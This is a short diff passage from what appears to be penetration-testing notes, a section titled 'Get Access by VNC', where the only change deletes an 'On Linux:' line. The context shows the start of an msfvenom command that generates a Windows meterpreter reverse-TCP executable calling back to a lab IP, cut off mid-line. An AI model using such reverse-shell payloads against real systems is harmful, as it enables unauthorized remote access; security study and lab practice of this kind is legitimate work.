@@ -60,7 +60,6 @@ run
 
 # Get Access by VNC
 
-On Linux:
 ```bash
 # Generate payload
 msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -f exe LHOST=10.10.1.13 \
